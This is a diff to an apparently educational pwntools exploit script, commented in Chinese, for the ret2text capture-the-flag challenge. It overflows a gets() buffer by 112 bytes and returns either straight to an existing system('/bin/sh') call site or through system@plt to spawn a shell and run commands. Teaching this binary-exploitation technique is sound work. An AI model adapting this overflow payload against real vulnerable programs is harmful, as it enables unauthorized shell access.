@@ -1,18 +1,23 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-ret2text —— 最基础的栈溢出 ROP：直接返回到程序中已有的 system("/bin/sh") 调用点。
+ret2text —— 最基础的栈溢出 ROP：直接返回到程序 .text 段中现成的 system("/bin/sh")。
 
 赛题条件（32 位 / Partial RELRO / 无 Canary / NX 开启 / 无 PIE）：
     main() 中使用 gets(buf) 造成无长度限制的栈溢出；
-    secure() 中本来就有 system("/bin/sh") 的代码（字符串位于 .rodata）。
-利用思路：
-    padding(0x6c + 4 = 112 字节) + system@plt + fake_ret + "/bin/sh"
+    secure() 中本来就有 system("/bin/sh") 的代码片段：
+        0x0804863a: mov dword ptr [esp], 0x8048763  ; "/bin/sh"
+        0x08048641: call 0x8048490 <system@plt>
+
+利用思路（与课堂课件一致）：
+    默认模式（MODE=text）：直接把返回地址覆盖为 0x0804863a，无需手工伪造参数栈帧；
+    对比模式（MODE=plt）：返回到 system@plt + fake_ret + "/bin/sh"（等价于 ret2libc1 写法）。
 
 运行前提：
     python3 + pwntools；需要 32 位运行库（Ubuntu: libc6-i386）。
 用法：
-    python3 exp_ret2text.py                 # 自动发送 id 并验证（非交互）
+    python3 exp_ret2text.py                 # 默认 .text 直跳并自动验证
+    python3 exp_ret2text.py MODE=plt        # 对比：走 system@plt 传参
     python3 exp_ret2text.py CMD="ls -al"    # 自定义拿 shell 后执行的命令
     python3 exp_ret2text.py INTERACTIVE=1   # 交互式 shell
 """
@@ -29,7 +34,8 @@ BIN = HERE / "ret2text"
 context.clear(arch="i386")
 context.log_level = os.environ.get("LOG", "info")
 
-OFFSET = 112  # ebp - buf(0x6c) + saved ebp(4)
+OFFSET = 112            # ebp - buf(0x6c) + saved ebp(4)
+SECURE_CALL = 0x0804863A  # secure() 中 mov [esp], "/bin/sh"; call system@plt
 
 
 def start():
@@ -67,18 +73,21 @@ def get_shell(io):
 
 def main():
     elf = ELF(str(BIN), checksec=False)
-    system_plt = elf.plt["system"]
-    bin_sh = next(elf.search(b"/bin/sh"))
-    log.info(f"system@plt = {hex(system_plt)}   '/bin/sh' = {hex(bin_sh)}   offset = {OFFSET}")
+    mode = (args.MODE or "text").lower()
 
     io = start()
     io.recvuntil(b"do you know anything?")
-    payload = flat(
-        b"A" * OFFSET,      # 覆盖 buf[100] + 对齐填充 + saved ebp
-        system_plt,         # 覆盖返回地址 -> system@plt
-        0xDEADBEEF,         # system 的“返回地址”占位（不会真的返回）
-        bin_sh,             # system 的第 1 个参数（cdecl：位于 [esp+4]）
-    )
+    if mode == "plt":
+        system_plt = elf.plt["system"]
+        bin_sh = next(elf.search(b"/bin/sh"))
+        log.info(f"[MODE=plt] system@plt = {hex(system_plt)}   '/bin/sh' = {hex(bin_sh)}   offset = {OFFSET}")
+        payload = flat(b"A" * OFFSET, system_plt, 0xDEADBEEF, bin_sh)
+    else:
+        log.info(f"[MODE=text] target = {hex(SECURE_CALL)} (secure() system('/bin/sh'))   offset = {OFFSET}")
+        payload = flat(
+            b"A" * OFFSET,      # 覆盖 buf[100] + 对齐填充 + saved ebp
+            SECURE_CALL,        # 直接返回到 secure() 内的 system("/bin/sh") 调用点
+        )
     assert b"\n" not in payload
     io.sendline(payload)
     get_shell(io)
